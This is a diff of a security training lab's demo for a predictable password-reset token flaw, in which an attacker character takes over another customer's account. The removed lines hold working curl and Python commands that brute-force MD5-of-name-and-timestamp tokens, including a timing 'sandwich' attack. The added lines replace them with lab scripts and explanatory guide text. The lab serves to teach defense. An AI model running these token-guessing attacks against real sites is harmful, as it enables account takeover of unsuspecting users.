@@ -12,6 +12,23 @@ severity: 5
 severity_reason: Builds a valid reset link and takes over any customer's account
 guide-1-field: customer
 guide-1-submit: default
+guide-3-field: secret
+guide-3-submit: default
+guide-8-field: customer
+guide-9-field: secret
+guide-9-submit: default
+guide-1-why: Anna is the attacker, and a customer too. She asks for a reset link for her own account: "If that customer exists, we have emailed a link."
+guide-2-why: Her own mailbox at Fjordpost Mail, her mail provider.
+guide-3-why: Her mailbox password. The newest mail holds her reset link: a token of 32 hex characters, the length of an MD5.
+guide-4-why: Anna's guess at the recipe, as a script: ask for a reset of her own account, read the token from her mail, and try MD5 of her name and the seconds around the portal's `Date` header.
+guide-5-why: `token = md5("anna.berg:<seconds>")  ✓`: the token is her name and the time, nothing secret.
+guide-6-why: Now Erik's reset. The mail goes to Erik, but the `Date` header comes to Anna: five seconds, five candidate tokens, and one opens "Choose a new password". The script chooses `taken-over-7`.
+guide-7-why: Anna signs in as Erik, in the Victim pane.
+guide-8-why: Erik's username.
+guide-9-why: The password Anna chose through his link: "Welcome back, erik.lund", his invoices. His old password no longer works.
+guide-10-why: Naive moves the clock to milliseconds: a thousand candidates in every second. The five-second guess finds nothing: `no match`.
+guide-11-why: So Anna asks for her own reset just before and just after Erik's. Her two tokens give their milliseconds away, and his lies between: a few dozen candidates, and one opens his reset page.
+guide-12-why: Fixed draws the token from the operating system's random generator and keeps only its hash. 64 hex characters, no clock in them: `0 candidates`.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Forgot_Password_Cheat_Sheet.html
 source: portal/src/variants/predictable-reset-token
 ---
@@ -29,156 +46,91 @@ portal answered her.
 
 ## Demo
 
-**1. Vulnerable.** In the Victim pane, ask for a reset link as Anna:
+**1. Vulnerable.** Anna asks for a reset link for her own account, in the Victim pane:
 
 ```victim
 anna.berg
 ```
 
-"If that customer exists, we have emailed a link." Now the same from the attacker box, where Anna
-can read her mail. Sign in to her Fjordpost mailbox:
+"If that customer exists, we have emailed a link." She reads it in her own mailbox at Fjordpost Mail:
 
-```attacker-terminal
-curl -s -c ~/mail-vulnerable.jar -o /dev/null -X POST http://mail:8025/login -d address=anna.berg@nordvik.example -d secret=lingon-sylt-12
+```victim-mail
+anna.berg@nordvik.example
 ```
 
-Ask for a reset of her own account and keep the server's `Date` header, the second it answered:
+Her mailbox password:
 
-```attacker-terminal
-d=$(curl -s -D - -o /dev/null -X POST http://portal:3000/v/predictable-reset-token/vulnerable/reset -d customer=anna.berg | grep -i '^date:' | cut -d' ' -f2- | tr -d '\r'); echo "$d"
+```victim
+lingon-sylt-12
 ```
 
-Read the token from the link in her mail:
+The newest mail: "Reset your Nordvik password", and a link that ends in `?token=` and 32 hex characters,
+the length of an MD5. Anna's guess at how it is made, as a short script on the attacker box:
 
 ```attacker-terminal
-t=$(curl -s -b ~/mail-vulnerable.jar http://mail:8025/ | grep -o 'vulnerable/reset/choose?token=[0-9a-f]*' | head -1 | cut -d= -f2); echo "$t"
+cat /opt/tools/reset-recipe.py
 ```
 
-32 hex characters: the length of an MD5. Try the obvious guess, MD5 of her name and the seconds
-around the `Date`:
+It asks for a reset of her own account, takes the second from the portal's `Date` header, reads the
+token from her mail and tries MD5 of her name and the seconds around it:
 
 ```attacker-terminal
-python3 -c 'import hashlib,sys,email.utils as e; s=int(e.parsedate_to_datetime(sys.argv[1]).timestamp()); print([f"anna.berg:{x}" for x in range(s-2,s+3) if hashlib.md5(f"anna.berg:{x}".encode()).hexdigest()==sys.argv[2]])' "$d" "$t"
+/opt/tools/reset-recipe.py anna.berg vulnerable
 ```
 
-`['anna.berg:…']`: the token is `md5("anna.berg:<unix seconds>")`. Now ask for Erik's reset, and try
-the five seconds around the server's answer against the link page:
+`token = md5("anna.berg:<seconds>")  ✓`. Now Erik's reset. The mail goes to Erik, but the `Date` header
+comes back to Anna: the five seconds around it are five candidates, and the one that opens "Choose a
+new password" is Erik's link, which only Erik was sent. The script chooses his new password with it:
 
 ```attacker-terminal
-tok=; d=$(curl -s -D - -o /dev/null -X POST http://portal:3000/v/predictable-reset-token/vulnerable/reset -d customer=erik.lund | grep -i '^date:' | cut -d' ' -f2- | tr -d '\r'); s=$(python3 -c 'import sys,email.utils as e; print(int(e.parsedate_to_datetime(sys.argv[1]).timestamp()))' "$d"); for x in $(seq $((s-2)) $((s+2))); do k=$(printf 'erik.lund:%s' "$x" | md5sum | cut -d' ' -f1); curl -s "http://portal:3000/v/predictable-reset-token/vulnerable/reset/choose?token=$k" | grep -q 'Choose a new password' && tok=$k && break; done; echo "$tok"
+/opt/tools/reset-guess.py erik.lund vulnerable taken-over-7
 ```
 
-One of five candidates opens "Choose a new password": Erik's link, which only Erik was sent. Choose
-his new password:
+`seconds …: token …  → reset page`, then `new password taken-over-7: Your password has been changed.`.
+Sign in as Erik in the Victim pane:
 
-```attacker-terminal
-curl -s -X POST http://portal:3000/v/predictable-reset-token/vulnerable/reset/choose -d token=$tok -d secret=taken-over-7 | grep -o 'Your password has been changed\.'
+```victim-link
+login
 ```
 
-and sign in as him:
-
-```attacker-terminal
-curl -s -c ~/erik-vulnerable.jar -b ~/erik-vulnerable.jar -L http://portal:3000/v/predictable-reset-token/vulnerable/login -d customer=erik.lund -d secret=taken-over-7 | grep -o 'Welcome back, [^<]*'
+```victim
+erik.lund
 ```
 
-`Welcome back, erik.lund`. His old password no longer works, and every session he had was ended.
+```victim
+taken-over-7
+```
+
+"Welcome back, erik.lund". His old password no longer works, and every session he had was ended.
 
 **2. Naive fix.** Reset the customer portal first (Erik gets his password back, and the mailboxes are
 emptied), then switch to *Naive fix* (press `2`). The developer moved to milliseconds: a thousand
-candidates in every second. Sign in to Anna's mailbox again:
+candidates in every second. The five-second guess:
 
 ```attacker-terminal
-curl -s -c ~/mail-naive.jar -o /dev/null -X POST http://mail:8025/login -d address=anna.berg@nordvik.example -d secret=lingon-sylt-12
+/opt/tools/reset-guess.py erik.lund naive taken-over-7
 ```
 
-The five-second guess finds nothing now:
+`no match`. So Anna sandwiches Erik's request between two of her own, as fast as they go. Each of her
+tokens is `md5("anna.berg:<milliseconds>")` within a second of its `Date`, so she finds both
+milliseconds from her own mail, and Erik's lies strictly between them:
 
 ```attacker-terminal
-tok=; d=$(curl -s -D - -o /dev/null -X POST http://portal:3000/v/predictable-reset-token/naive/reset -d customer=erik.lund | grep -i '^date:' | cut -d' ' -f2- | tr -d '\r'); s=$(python3 -c 'import sys,email.utils as e; print(int(e.parsedate_to_datetime(sys.argv[1]).timestamp()))' "$d"); for x in $(seq $((s-2)) $((s+2))); do k=$(printf 'erik.lund:%s' "$x" | md5sum | cut -d' ' -f1); curl -s "http://portal:3000/v/predictable-reset-token/naive/reset/choose?token=$k" | grep -q 'Choose a new password' && tok=$k && break; done; echo "$tok"
+/opt/tools/reset-sandwich.py erik.lund naive taken-over-7
 ```
 
-So Anna sandwiches Erik's request between two of her own, as fast as the shell can send them:
+A few dozen candidates (`37 candidates`, say), then `token …  → reset page` and the new password.
+Erik's three sign-in fences above open his invoices again. More digits of the clock made the search
+bigger, not impossible: the attacker controls when the requests around the victim's happen.
+
+**3. Fixed.** Reset the customer portal first, then switch to *Fixed* (press `3`). The same sandwich:
 
 ```attacker-terminal
-for u in anna.berg erik.lund anna.berg; do curl -s -D - -o /dev/null -X POST http://portal:3000/v/predictable-reset-token/naive/reset -d customer=$u | grep -i '^date:' | cut -d' ' -f2- | tr -d '\r'; done > ~/dates-naive.txt; cat ~/dates-naive.txt
+/opt/tools/reset-sandwich.py erik.lund fixed taken-over-7
 ```
 
-Her two newest links, newest first:
-
-```attacker-terminal
-curl -s -b ~/mail-naive.jar http://mail:8025/ | grep -o 'naive/reset/choose?token=[0-9a-f]*' | uniq | head -2 | cut -d= -f2 > ~/anna-tokens-naive.txt; cat ~/anna-tokens-naive.txt
-```
-
-Each of her tokens is `md5("anna.berg:<milliseconds>")` within a second of its `Date`, so she finds
-both milliseconds offline, and Erik's lies strictly between them. The candidates:
-
-```attacker-terminal
-python3 -c 'import hashlib,sys,email.utils as e; d=open(sys.argv[1]).read().splitlines(); t=open(sys.argv[2]).read().split(); s=lambda x: int(e.parsedate_to_datetime(x).timestamp())*1000; f=lambda x,k: next((m for m in range(s(x)-1000,s(x)+2000) if hashlib.md5(f"anna.berg:{m}".encode()).hexdigest()==k),None); a=f(d[0],t[1]); b=f(d[2],t[0]); r=range(a+1,b) if None not in (a,b) and b-a<=300 else []; [print(m) for m in r]' ~/dates-naive.txt ~/anna-tokens-naive.txt > ~/ms-naive.txt; wc -l < ~/ms-naive.txt
-```
-
-A few dozen milliseconds. Try each against the link page:
-
-```attacker-terminal
-tok=; for x in $(cat ~/ms-naive.txt); do k=$(printf 'erik.lund:%s' "$x" | md5sum | cut -d' ' -f1); curl -s "http://portal:3000/v/predictable-reset-token/naive/reset/choose?token=$k" | grep -q 'Choose a new password' && tok=$k && break; done; echo "$tok"
-```
-
-Erik's token again. The rest is the same as before:
-
-```attacker-terminal
-curl -s -X POST http://portal:3000/v/predictable-reset-token/naive/reset/choose -d token=$tok -d secret=taken-over-7 | grep -o 'Your password has been changed\.'
-```
-
-```attacker-terminal
-curl -s -c ~/erik-naive.jar -b ~/erik-naive.jar -L http://portal:3000/v/predictable-reset-token/naive/login -d customer=erik.lund -d secret=taken-over-7 | grep -o 'Welcome back, [^<]*'
-```
-
-`Welcome back, erik.lund`. More digits of the clock made the search bigger, not impossible: the
-attacker controls when the requests around the victim's happen.
-
-**3. Fixed.** Reset the customer portal first, then switch to *Fixed* (press `3`). Sign in to Anna's
-mailbox:
-
-```attacker-terminal
-curl -s -c ~/mail-fixed.jar -o /dev/null -X POST http://mail:8025/login -d address=anna.berg@nordvik.example -d secret=lingon-sylt-12
-```
-
-The five seconds:
-
-```attacker-terminal
-tok=; d=$(curl -s -D - -o /dev/null -X POST http://portal:3000/v/predictable-reset-token/fixed/reset -d customer=erik.lund | grep -i '^date:' | cut -d' ' -f2- | tr -d '\r'); s=$(python3 -c 'import sys,email.utils as e; print(int(e.parsedate_to_datetime(sys.argv[1]).timestamp()))' "$d"); for x in $(seq $((s-2)) $((s+2))); do k=$(printf 'erik.lund:%s' "$x" | md5sum | cut -d' ' -f1); curl -s "http://portal:3000/v/predictable-reset-token/fixed/reset/choose?token=$k" | grep -q 'Choose a new password' && tok=$k && break; done; echo "$tok"
-```
-
-Nothing. The sandwich:
-
-```attacker-terminal
-for u in anna.berg erik.lund anna.berg; do curl -s -D - -o /dev/null -X POST http://portal:3000/v/predictable-reset-token/fixed/reset -d customer=$u | grep -i '^date:' | cut -d' ' -f2- | tr -d '\r'; done > ~/dates-fixed.txt; cat ~/dates-fixed.txt
-```
-
-```attacker-terminal
-curl -s -b ~/mail-fixed.jar http://mail:8025/ | grep -o 'fixed/reset/choose?token=[0-9a-f]*' | uniq | head -2 | cut -d= -f2 > ~/anna-tokens-fixed.txt; cat ~/anna-tokens-fixed.txt
-```
-
-64 hex characters now, and no clock in them:
-
-```attacker-terminal
-python3 -c 'import hashlib,sys,email.utils as e; d=open(sys.argv[1]).read().splitlines(); t=open(sys.argv[2]).read().split(); s=lambda x: int(e.parsedate_to_datetime(x).timestamp())*1000; f=lambda x,k: next((m for m in range(s(x)-1000,s(x)+2000) if hashlib.md5(f"anna.berg:{m}".encode()).hexdigest()==k),None); a=f(d[0],t[1]); b=f(d[2],t[0]); r=range(a+1,b) if None not in (a,b) and b-a<=300 else []; [print(m) for m in r]' ~/dates-fixed.txt ~/anna-tokens-fixed.txt > ~/ms-fixed.txt; wc -l < ~/ms-fixed.txt
-```
-
-`0`: no millisecond makes her tokens, so there is nothing to put between them.
-
-```attacker-terminal
-tok=; for x in $(cat ~/ms-fixed.txt); do k=$(printf 'erik.lund:%s' "$x" | md5sum | cut -d' ' -f1); curl -s "http://portal:3000/v/predictable-reset-token/fixed/reset/choose?token=$k" | grep -q 'Choose a new password' && tok=$k && break; done; echo "$tok"
-```
-
-```attacker-terminal
-curl -s -X POST http://portal:3000/v/predictable-reset-token/fixed/reset/choose -d token=$tok -d secret=taken-over-7 | grep -o 'Your password has been changed\.'
-```
-
-```attacker-terminal
-curl -s -c ~/erik-fixed.jar -b ~/erik-fixed.jar -L http://portal:3000/v/predictable-reset-token/fixed/login -d customer=erik.lund -d secret=taken-over-7 | grep -o 'Welcome back, [^<]*'
-```
-
-No token, no change, no sign-in: Erik's password is still his own.
+`0 candidates`: Anna's tokens are 64 hex characters now, with no clock in them, so no millisecond makes
+them and there is nothing to put between them. Erik's password is still his own.
 
 ## Why
 
